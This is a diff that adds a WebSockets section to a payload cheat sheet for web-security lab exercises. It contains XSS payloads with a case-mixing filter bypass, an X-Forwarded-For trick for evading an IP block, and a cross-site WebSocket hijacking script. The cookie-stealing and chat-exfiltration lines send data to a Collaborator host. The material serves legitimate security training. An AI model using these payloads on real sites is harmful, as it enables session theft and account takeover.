@@ -33,7 +33,7 @@ topics still to be filled in.
 | 11 | [Path Traversal](#path-traversal) | TODO |
 | 12 | [Access Control Vulnerabilities](#access-control-vulnerabilities) | Filled |
 | 13 | [Authentication](#authentication) | TODO |
-| 14 | [WebSockets](#websockets) | TODO |
+| 14 | [WebSockets](#websockets) | Filled |
 | 15 | [Web Cache Poisoning](#web-cache-poisoning) | TODO |
 | 16 | [Insecure Deserialization](#insecure-deserialization) | TODO |
 | 17 | [Information Disclosure](#information-disclosure) | TODO |
@@ -2926,7 +2926,69 @@ Cookie: session=<WIENER-SESSION>
 
 ## WebSockets {#websockets}
 
-> **TODO** - add WebSockets payloads.
+### Lab: Manipulating WebSocket messages to exploit vulnerabilities
+
+**Payloads**
+
+```text
+{"user":"You","content":"<img src=1 onerror='alert(window.origin)'>"}
+```
+
+**Exam payload:**
+
+```text
+{"user":"You","content":"<img src=1 oNeRrOr=fetch(`https://YOUR-COLLABORATOR.oastify.com/?c=`+encodeURIComponent(document.cookie))>"}
+```
+
+- Write something in Live Chat, capture the WebSocket message in Burp Proxy → WebSocket history → Send to Repeater, change the message payload to inject XSS. The server HTML-encodes `<` and `>` but the event-handler check is case-sensitive, so `oNeRrOr` bypasses it. Backtick-delimited `fetch` avoids quote escaping. Swap `alert` for the cookie stealer whenever you want the support agent's session.
+
+---
+
+### Lab: Manipulating the WebSocket handshake to exploit vulnerabilities
+
+**Payloads**
+
+```
+X-Forwarded-For: 1.1.1.1
+```
+
+```text
+{"message":"<img src=1 oNeRrOr=alert`1`>"}
+```
+
+**Exam payload:**
+
+```
+X-Forwarded-For: 1.1.1.1
+```
+
+```text
+{"message":"<img src=1 oNeRrOr=document.location=`https://YOUR-COLLABORATOR.oastify.com/?c=`+document.cookie>"}
+```
+
+- The lab IP-blacklists your connection after suspicious payloads. Add `X-Forwarded-For: 1.1.1.1` to the WebSocket handshake in Burp Repeater (WebSocket history → Send to Repeater → add header → Connect/Reconnect), then send the message with mixed-case `oNeRrOr` event handler to bypass `htmlEncode()`. The cookie stealer exfiltrates the support agent's session to your Collaborator.
+
+---
+
+### Lab: Cross-site WebSocket hijacking
+
+**Payloads**
+
+```javascript
+<script>
+var ws = new WebSocket('wss://YOUR-LAB-ID.web-security-academy.net/chat');
+ws.onopen = function() { ws.send('READY'); };
+ws.onmessage = function(event) {
+    fetch('https://YOUR-COLLABORATOR.oastify.com/log?c=' + encodeURIComponent(event.data), {method: 'POST', mode: 'no-cors'});
+};
+</script>
+```
+
+**Exam payload:**
+
+Same payload as above — host on the exploit server, deliver to the victim, check the Collaborator access log for chat messages containing the password reset secret, then log in as the victim.
+
+- The session cookie is `SameSite=None` with no CSRF token in the WebSocket handshake. A malicious page on a different origin can open a WebSocket to the target, the browser attaches the session cookie automatically, and the server sends the full chat history on connection. Read messages containing the reset secret, then authenticate as the victim.
 
 ## Web Cache Poisoning {#web-cache-poisoning}
 
